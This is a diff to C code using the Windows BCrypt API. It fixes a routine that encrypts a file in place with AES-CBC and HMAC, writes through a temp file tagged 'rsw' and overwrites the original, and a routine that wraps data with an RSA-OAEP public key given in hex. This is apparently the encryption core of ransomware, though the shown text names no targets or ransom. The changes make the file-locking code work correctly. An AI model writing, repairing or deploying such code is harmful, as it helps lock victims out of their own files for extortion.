@@ -64,7 +64,7 @@ int derive_hmac_key(const unsigned char *aes_key, unsigned char *hmac_key) {
     }
     const char *info = "hmac_key";
     size_t info_len = strlen(info);
-    unsigned char input[info_len + 1];
+    unsigned char input[16] = {0};
     memcpy(input, info, info_len);
     input[info_len] = 0x01;
     int ret = compute_hmac(prk, input, info_len + 1, hmac_key);
@@ -75,7 +75,7 @@ int derive_hmac_key(const unsigned char *aes_key, unsigned char *hmac_key) {
 }
 
 // Encrypts a file using AES-CBC with HMAC for integrity.
-// Process: Generate IV, derive HMAC key, encrypt chunks, compute HMAC over ciphertext, write IV + ciphertext + HMAC.
+// Process: Generate IV, derive HMAC key, encrypt chunks, compute HMAC over IV+ciphertext, write IV + ciphertext + HMAC.
 int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
     int err = ERR_SUCCESS;
     if (!filepath || !key) {
@@ -90,21 +90,23 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
     BCRYPT_HASH_HANDLE h_hmac = NULL;
     unsigned char iv[IV_SIZE];
     BOOL success = FALSE;
+    BOOL first_chunk = TRUE;
     DWORD bytes_read = 0, bytes_written = 0;
     unsigned char buffer[BUFFER_CHUNK_SIZE];
     ULONG encrypted_len = 0;
     NTSTATUS status;
     char temp_file[MAX_PATH] = {0};
     unsigned char hmac_key[HMAC_SIZE];
-    if (_snprintf_s(temp_file, sizeof(temp_file), _TRUNCATE, "%s.tmp", filepath) == -1) {
-        err = ERR_GENERAL;
-        return err;
-    }
+    unsigned char *temp_enc = NULL;
+    LARGE_INTEGER file_size;
+    size_t total_len = 0;
+    size_t processed = 0;
     if (generate_random_key(iv, sizeof(iv)) != ERR_SUCCESS) {
         err = ERR_CRYPTO_OP;
         return err;
     }
     if (derive_hmac_key(key, hmac_key) != ERR_SUCCESS) {
+        zero_memory(hmac_key, sizeof(hmac_key));
         err = ERR_CRYPTO_OP;
         return err;
     }
@@ -113,8 +115,18 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
         err = ERR_FILE_OPEN;
         goto cleanup;
     }
+    if (!GetFileSizeEx(h_input, &file_size)) {
+        err = ERR_GENERAL;
+        goto cleanup;
+    }
+    total_len = (size_t)file_size.QuadPart;
+    if (make_temp_path(filepath, "rsw", temp_file, sizeof(temp_file)) != ERR_SUCCESS) {
+        err = ERR_GENERAL;
+        goto cleanup;
+    }
     h_output = CreateFileA(temp_file, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (h_output == INVALID_HANDLE_VALUE) {
+        DeleteFileA(temp_file);
         err = ERR_FILE_OPEN;
         goto cleanup;
     }
@@ -138,11 +150,6 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
         err = ERR_CRYPTO_OP;
         goto cleanup;
     }
-    status = BCryptSetProperty(h_key, BCRYPT_INITIALIZATION_VECTOR, iv, sizeof(iv), 0);
-    if (!BCRYPT_SUCCESS(status)) {
-        err = ERR_CRYPTO_OP;
-        goto cleanup;
-    }
     status = BCryptOpenAlgorithmProvider(&h_hmac_alg, BCRYPT_SHA256_ALGORITHM, NULL, BCRYPT_ALG_HANDLE_HMAC_FLAG);
     if (!BCRYPT_SUCCESS(status)) {
         err = ERR_CRYPTO_OP;
@@ -153,34 +160,36 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
         err = ERR_CRYPTO_OP;
         goto cleanup;
     }
-    unsigned char *temp_enc = NULL;
-    while (ReadFile(h_input, buffer, sizeof(buffer), &bytes_read, NULL)) {
-        if (bytes_read == 0) {
-            break;
-        }
-        ULONG flags = (bytes_read < sizeof(buffer)) ? BCRYPT_BLOCK_PADDING : 0;
-        status = BCryptEncrypt(h_key, buffer, bytes_read, NULL, NULL, 0, NULL, 0, &encrypted_len, flags);
-        if (!BCRYPT_SUCCESS(status)) {
-            err = ERR_CRYPTO_OP;
+    status = BCryptHashData(h_hmac, iv, sizeof(iv), 0);
+    if (!BCRYPT_SUCCESS(status)) {
+        err = ERR_CRYPTO_OP;
+        goto cleanup;
+    }
+    while (processed < total_len) {
+        DWORD to_read = (DWORD)min(sizeof(buffer), total_len - processed);
+        if (!ReadFile(h_input, buffer, to_read, &bytes_read, NULL) || bytes_read != to_read) {
+            err = ERR_GENERAL;
             goto cleanup;
         }
-        temp_enc = malloc(encrypted_len);
+        processed += bytes_read;
+        ULONG flags = (processed >= total_len) ? BCRYPT_BLOCK_PADDING : 0;
+        temp_enc = malloc(bytes_read + 16);
         if (!temp_enc) {
             err = ERR_MEMORY_ALLOC;
             goto cleanup;
         }
-        status = BCryptEncrypt(h_key, buffer, bytes_read, NULL, NULL, 0, temp_enc, encrypted_len, &encrypted_len, flags);
+        status = BCryptEncrypt(h_key, buffer, bytes_read, NULL,
+                               first_chunk ? iv : NULL,
+                               first_chunk ? sizeof(iv) : 0,
+                               temp_enc, bytes_read + 16, &encrypted_len, flags);
         if (!BCRYPT_SUCCESS(status)) {
             err = ERR_CRYPTO_OP;
-            free(temp_enc);
-            temp_enc = NULL;
             goto cleanup;
         }
+        first_chunk = FALSE;
         status = BCryptHashData(h_hmac, temp_enc, encrypted_len, 0);
         if (!BCRYPT_SUCCESS(status)) {
             err = ERR_CRYPTO_OP;
-            free(temp_enc);
-            temp_enc = NULL;
             goto cleanup;
         }
         success = WriteFile(h_output, temp_enc, encrypted_len, &bytes_written, NULL);
@@ -202,6 +211,10 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
         err = ERR_GENERAL;
         goto cleanup;
     }
+    if (!FlushFileBuffers(h_output)) {
+        err = ERR_GENERAL;
+        goto cleanup;
+    }
     if (h_input != INVALID_HANDLE_VALUE) {
         CloseHandle(h_input);
         h_input = INVALID_HANDLE_VALUE;
@@ -210,13 +223,12 @@ int encrypt_file_aes_cbc(const char *filepath, const unsigned char *key) {
         CloseHandle(h_output);
         h_output = INVALID_HANDLE_VALUE;
     }
-    if (!MoveFileExA(temp_file, filepath, MOVEFILE_REPLACE_EXISTING)) {
+    if (!MoveFileExA(temp_file, filepath, MOVEFILE_REPLACE_EXISTING | MOVEFILE_WRITE_THROUGH)) {
         DeleteFileA(temp_file);
         err = ERR_GENERAL;
         goto cleanup;
     }
-    zero_memory(hmac_key, sizeof(hmac_key));
-    return err;
+    goto cleanup;
 cleanup:
     zero_memory(hmac_key, sizeof(hmac_key));
     if (temp_enc) {
@@ -258,13 +270,13 @@ int encrypt_rsa_oaep(const unsigned char *data, size_t data_len, const char *rsa
     BCRYPT_ALG_HANDLE h_alg = NULL;
     BCRYPT_KEY_HANDLE h_key = NULL;
     NTSTATUS status;
+    ULONG out_len = 0;
     unsigned char n_bytes[RSA_MODULUS_SIZE];
     unsigned char *key_blob = NULL;
     if (hex_to_bytes(rsa_n_hex, n_bytes, sizeof(n_bytes)) != ERR_SUCCESS) {
         err = ERR_GENERAL;
         return err;
     }
-    reverse_bytes(n_bytes, sizeof(n_bytes));
     BCRYPT_RSAKEY_BLOB blob = {0};
     blob.Magic = BCRYPT_RSAPUBLIC_MAGIC;
     blob.BitLength = RSA_BIT_LENGTH;
@@ -295,23 +307,24 @@ int encrypt_rsa_oaep(const unsigned char *data, size_t data_len, const char *rsa
         goto cleanup;
     }
     BCRYPT_OAEP_PADDING_INFO padding_info = { BCRYPT_SHA256_ALGORITHM, NULL, 0 };
-    status = BCryptEncrypt(h_key, (PUCHAR)data, (ULONG)data_len, &padding_info, NULL, 0, NULL, 0, (ULONG*)encrypted_len, BCRYPT_PAD_OAEP);
+    status = BCryptEncrypt(h_key, (PUCHAR)data, (ULONG)data_len, &padding_info, NULL, 0, NULL, 0, &out_len, BCRYPT_PAD_OAEP);
     if (!BCRYPT_SUCCESS(status)) {
         err = ERR_CRYPTO_OP;
         goto cleanup;
     }
-    *encrypted_key = malloc(*encrypted_len);
+    *encrypted_key = malloc(out_len);
     if (!*encrypted_key) {
         err = ERR_MEMORY_ALLOC;
         goto cleanup;
     }
-    status = BCryptEncrypt(h_key, (PUCHAR)data, (ULONG)data_len, &padding_info, NULL, 0, *encrypted_key, (ULONG)*encrypted_len, (ULONG*)encrypted_len, BCRYPT_PAD_OAEP);
+    status = BCryptEncrypt(h_key, (PUCHAR)data, (ULONG)data_len, &padding_info, NULL, 0, *encrypted_key, out_len, &out_len, BCRYPT_PAD_OAEP);
     if (!BCRYPT_SUCCESS(status)) {
         err = ERR_CRYPTO_OP;
         free(*encrypted_key);
         *encrypted_key = NULL;
         goto cleanup;
     }
+    *encrypted_len = out_len;
     BCryptDestroyKey(h_key);
     BCryptCloseAlgorithmProvider(h_alg, 0);
     return err;
